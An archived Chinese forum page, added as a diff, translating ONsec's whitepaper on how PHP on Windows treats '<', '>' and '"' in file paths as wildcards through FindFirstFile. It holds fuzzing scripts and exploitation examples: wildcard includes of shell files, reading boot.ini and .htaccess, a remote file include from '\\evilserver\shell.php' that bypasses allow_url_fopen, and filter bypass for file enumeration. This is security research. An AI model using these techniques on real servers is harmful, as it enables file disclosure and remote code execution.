@@ -1,0 +1,243 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>[译文]当windows遇上php——路径爆破</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>[译文]当windows遇上php——路径爆破</h1>
+
+<div class="meta">
+
+作者：音符
+
+<br>
+
+发布时间：2014-07-25 15:20:15
+
+<br>
+
+浏览：5248
+
+&nbsp;&nbsp;
+
+评论：18
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">[译文]当windows遇上php——路径爆破</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2014-07-25 15:20:15</span>
+<span class="meta_comments"><a href="articles-27472.html#comments">18</a></span>
+                        <span class="meta_author"><a href="members-profile-5639.html" title="音符" rel="author" class="article-meta-data"><i class="fa fa-user"></i>音符</a></span>
+                        <span class="meta_eyes">5248</span>
+                        <span class="meta_thumbs_up">6</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><br>
+<br>
+//翻译老外的文章。<br>
+//原作者： ONsec – security research team<br>
+//译者：音符[<a href="https://www.t00ls.com/" target="_blank">th1nk.info</a>]&nbsp;&nbsp;from XDSEC&amp;BTC<br>
+<br>
+1.开场白<br>
+此次所披露的是以下网页中提出的问题所取得的测试结果：<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fcode.google.com%2Fp%2Fpasc2at%2Fwiki%2FSimplifiedChinese" target="_blank">http://code.google.com/p/pasc2at/wiki/SimplifiedChinese</a><div id="code0"><pre><code class="php">&lt;?php<br>
+for ($i=0; $i&lt;255; $i++) {<br>
+$url = '1.ph' . chr($i);<br>
+$tmp = @file_get_contents($url);<br>
+if (!empty($tmp)) echo chr($i) . "\r\n";<br>
+}<br>
+?&gt;</code></pre></div>已知1.php存在，以上脚本访问的结果是：<br>
+<div class="quote"><blockquote>&nbsp; &nbsp; 1.php<br>
+<br>
+&nbsp; &nbsp; 1.phP<br>
+<br>
+&nbsp; &nbsp; 1.ph&lt;<br>
+<br>
+&nbsp; &nbsp; 1.ph&gt;</blockquote></div><br>
+
+<br>
+都能得到返回。<br>
+前两种能返回结果是总所周知的（因为windows的文件系统支持大小的互转的机制），另外的两种返回引起了我们的注意。<br>
+测试php版本：PHP4.9,PHP5.2,PHP5.3,PHP6.0<br>
+测试系统：WINXP SP3 X32,WINXP SP2 X64，WIN7,WIN2K3<br>
+经测试我们得出的结论是：<font color="#ff0000">该漏洞影响所有的windows+php版本</font><br>
+<br>
+<br>
+<br>
+<br>
+2.深入探查模糊测试的结果为了继续深入探查关于该bug的信息，我们对demo做了些许修改：<div id="code1"><pre><code class="php">&lt;?php<br>
+for ($j=0; $j&lt;256; $j++) {<br>
+for ($i=0; $i&lt;256; $i++) {<br>
+$url = '1.p' . chr($j) . chr($i);<br>
+$tmp = @file_get_contents($url);<br>
+if (!empty($tmp)) echo chr($j) . chr($i) . "\r\n";<br>
+}<br>
+}<br>
+?&gt;</code></pre></div>在调试php解释器的过程中，我们将此“神奇”的漏洞归结为一个Winapi 函数<font color="#ff0000">FindFirstFile(）</font>(<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fmsdn.microsoft.com%2Fen-us%2Flibrary%2Faa364418%2528v%3Dvs.85%2529.aspx" target="_blank">http://msdn.microsoft.com/en-us/library/aa364418(v=vs.85).aspx</a>)所产生的结果.更好玩的是，当跟踪函数调用栈的过程中我们发现字符”&gt;”被替换成”?”，字符”&lt;”被替换成”*”，而符号”（双引号）被替换成一个”.”字符。这在2007年msdn公开的文档中被提及：<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fmsdn.microsoft.com%2Fen-us%2Flibrary%2Fcommunity%2Fhistory%2Faa364418%2528v%3Dvs.85%2529.aspx%3Fid%3D3" target="_blank">http://msdn.microsoft.com/en-us/library/community/history/aa364418%28v=vs.85%29.aspx?id=3</a><br>
+<br>
+<br>
+ <font color="#ff0000"> 但是此bug至今未被任何windows旗下所发行的任何版本修复！</font><br>
+&nbsp;&nbsp;我们要阐明的是，该函数FindFirstFile()在php下的运用远远不至于file_get_contents().关于该bug可以利用的函数我们已经列了如下一表：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1407/1407251518d943e12af75a0f83.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1407/1407251518d943e12af75a0f83.png" class="size-full visible animated" width="480px"></a></div><br>
+此外，我们还发现该利用也可以被运用到c++中，以下采用来自msdn的例子：<div id="code2"><pre><code class="cpp">#include &lt;windows.h&gt;<br>
+#include &lt;tchar.h&gt;<br>
+#include &lt;stdio.h&gt;<br>
+void _tmain(int argc, TCHAR *argv[])<br>
+{<br>
+WIN32_FIND_DATA FindFileData;<br>
+HANDLE hFind;<br>
+if( argc != 2 )<br>
+{<br>
+_tprintf(TEXT("Usage: %s [target_file]\n"), argv[0]);<br>
+return;<br>
+}<br>
+_tprintf (TEXT("Target file is %s\n"), argv[1]);<br>
+hFind = FindFirstFile(argv[1], &amp;FindFileData);<br>
+if (hFind == INVALID_HANDLE_VALUE)<br>
+{<br>
+printf ("FindFirstFile failed (%d)\n", GetLastError());<br>
+return;<br>
+}<br>
+else<br>
+{<br>
+_tprintf (TEXT("The first file found is %s\n"),<br>
+FindFileData.cFileName);<br>
+FindClose(hFind);<br>
+}<br>
+}</code></pre></div>当传入参数”c:\bo&lt;”时，成功访问到boot.ini文件。<br>
+<br>
+3.利用方法总结<ul><li>当调用FindFirstFile()函数时，”&lt;”被替换成”*”,这意味该规则可以使”&lt;”替换多个任意字符，但是测试中发现并不是所有情况都如我们所愿。<font color="#ff0000">所以，为了确保能够使”&lt;”被替换成”*”,应当采用”&lt;&lt;”</font></li><li><font color="#00ff00">EXAMPLE:include(‘shell&lt;’);&nbsp;&nbsp;或者include(‘shell&lt;&lt;’);&nbsp; &nbsp; //当文件夹中超过一个以shell打头的文件时，该执行取按字母表排序后的第一个文件。</font></li><li>当调用FindFirstFile()函数时，”&gt;”被替换成”?”,这意味这”&gt;”可以替换单个任意字符</li><li><font color="#00ff00">EXAMPLE：include(‘shell.p&gt;p’);&nbsp; &nbsp; //当文件中超过一个以shell.p?p 通配时，该执行取按字母表排序后的第一个文件。</font></li><li>当调用FindFirstFile()函数时，”"”(双引号)被替换成”.”</li><li><font color="#00ff00">EXAMPLE:include(‘shell”php’);&nbsp; &nbsp; //===&gt;include(‘shell.php’);</font></li><li>如果文件名第一个字符是”.”的话，读取时可以忽略之</li><li><font color="#00ff00">EXAMPLE：fopen(‘.htacess’);&nbsp;&nbsp;//==&gt;fopen(‘htacess’);&nbsp; &nbsp;//加上第一点中的利用 ==&gt;fopen(‘h&lt;&lt;’);</font></li><li>文件名末尾可以加上一系列的/或者\的合集，你也可以在/或者\中间加上.字符，只要确保最后一位为”.”</li><li><font color="#00ff00">EXAMPLE：fopen(“config.ini\\.//\/\/\/.”);==&gt;&nbsp;&nbsp;fopen(‘config.ini\./.\.’); ==&gt;fopen(‘config.ini/////.’)==&gt;fopen(‘config.ini…..’)&nbsp; &nbsp;//译者注：此处的利用我不是很理解，有何作用？截断？</font></li><li>该函数也可以调用以”\\”打头的网络共享文件，当然这会耗费不短的时间。补充一点，如果共享名不存在时，该文件操作将会额外耗费4秒钟的时间，并可能触发时间响应机制以及max_execution_time抛错。所幸的是，该利用可以用来绕过<font color="#ff0000">allow_url_fopen=Off</font> 并最终导致一个<font color="#ff0000">RFI（远程文件包含）</font></li><li><font color="#00ff00">EXAMPLE：include (‘\\evilserver\shell.php’);</font></li><li>用以下方法还可以切换文件的盘名</li><li><font color="#00ff00">include(‘\\.\C:\my\file.php\..\..\..\D:\anotherfile.php’);</font></li><li>选择磁盘命名语法可以用来绕过斜线字符过滤</li><li><font color="#00ff00">file_get_contents(‘C:boot.ini’); //==&gt;&nbsp;&nbsp;file_get_contents (‘C:/boot.ini’);</font></li><li>在php的命令行环境下（php.exe）,关于系统保留名文件的利用细节</li><li><font color="#00ff00">EXAMPLE:file_get_contents(‘C:/tmp/con.jpg’); //此举将会无休无止地从CON设备读取0字节，直到遇到eof</font></li><li><font color="#00ff00">EXAMPLE:file_put_contents(‘C:/tmp/con.jpg’,chr(0×07));&nbsp;&nbsp;//此举将会不断地使服务器发出类似哔哔的声音</font></li></ul><br>
+<br>
+4.更深入的利用方法<br>
+除了以上已经展示的方法，你可以用下面的姿势来绕过WAF或者文件名过滤请思考该例：<div id="code3"><pre><code class="php">&lt;?php<br>
+file_get_contents("/images/".$_GET['a'].".jpg");<br>
+//or another function from Table 1, i.e. include().<br>
+?&gt;</code></pre></div>访问test.php?a=../a&lt;%00<br>
+可能出现两种结果<ul><li>Warning: include(/images/../a&lt;) [function.include]: failed to open stream:Invalid argument in。。。</li><li>Warning: include(/images/../a&lt;) [function.include]: failed to open stream:Permission denied。。</li></ul><br>
+如果是第一种情况，说明不存在a打头的文件，第二种则存在。<br>
+<br>
+此外，有记录显示，有时网站会抛出如下错误：<blockquote><br>
+Warning: include(/admin_h1d3) [function.include]: failed to open stream: Permission denied..</blockquote><br>
+这说明该文件夹下存在一个以上以a打头的文件（夹），并且第一个就是admin_h1d3。<br>
+<br>
+5.结论<br>
+&nbsp;&nbsp;实验告诉我们，php本身没有那么多的漏洞，我们所看到是：过分的依赖于另一种程序语言（注：如文中的漏洞产自与winapi的一个BUG），并且直接强制使用，将会导致细微的错误(bug)，并最终造成危害(vul).这样便拓宽了模糊测试的范畴（译者注：并不仅仅去研究web层面，而深入到系统底层），并最终导致IDS，IPS的规则更新。诚然，代码需要保护，需要补丁，需要升级与扩充。但是，这并不是我们真正要去关注的问题。在当下，我认为我们更谨慎地去书写更多更严厉的过滤规则，正如我们一直在做的一样。任重道远，精益求精。<br>
+&nbsp; &nbsp;因为这是基础应用层的问题，所以我们猜想类似的问题可能出现在其他web应用中。于是我们还测试了mysql5,而实验结果表明，mysql5并不存在类似的漏洞。但是我们仍认为：类似的漏洞将会出现在诸如Perl、Python、Ruby等解释性语言上。<br>
+6.RefererPHP application source code audits advanced technology:<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fcode.google.com%2Fp%2Fpasc2at%2Fwiki%2FSimplifiedChinese" target="_blank">http://code.google.com/p/pasc2at/wiki/SimplifiedChinese</a><br>
+MSDN FindFirstFile Function reference:<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fmsdn.microsoft.com%2Fen-us%2Flibrary%2Faa364418" target="_blank">http://msdn.microsoft.com/en-us/library/aa364418</a>(v=vs.85).aspx<br>
+MSDN comments history:<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fmsdn.microsoft.com%2Fen-us%2Flibrary%2Fcommunity%2Fhistory%2Faa364418" target="_blank">http://msdn.microsoft.com/en-us/library/community/history/aa364418</a>(v=vs.85).aspx?id=3<br>
+MSDN article «Naming Files, Paths, and Namespaces»:<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fmsdn.microsoft.com%2Fen-us%2Flibrary%2Faa365247" target="_blank">http://msdn.microsoft.com/en-us/library/aa365247</a>(v=vs.85).aspx<br>
+Technet article «Managing Files and Directories»:<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Ftechnet.microsoft.com%2Fen-us%2Flibrary%2Fcc722482.aspx" target="_blank">http://technet.microsoft.com/en-us/library/cc722482.aspx</a><br>
+Paper «Technique of quick exploitation of 2blind SQL Injection»:<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.exploit-db.com%2Fpapers%2F13696%2F" target="_blank">http://www.exploit-db.com/papers/13696/</a><br>
+<br>
+ ==================================================================<br>
+全文完。<br>
+原文pdf：<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fonsec.ru%2Fonsec.whitepaper-02.eng.pdf" target="_blank">http://onsec.ru/onsec.whitepaper-02.eng.pdf</a><br>
+<br>
+<font color="Red">注：该文是2011年底发表的一篇白皮书，至今该bug依然存在。我在几个月前做CUIT的一个CTF时偶遇了一道该bug的利用，当时便是看的此文，当时只是粗粗读了一下，写了一个php的脚本去跑目录。今回闲来无事，翻译整理了一番。</font><br>
+/*求tubi～<br>
+blog求友链：<a href="https://www.t00ls.com/" target="_blank">www.th1nk.info</a>*/</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/56/39_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-5639.html"><span>音符</span></a><span class="posts">35篇文章</span><span class="posts">806篇回复</span><span class="verify"><img src="/images/certification.png" alt="西安电子科技大学 学生" title="西安电子科技大学 学生"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
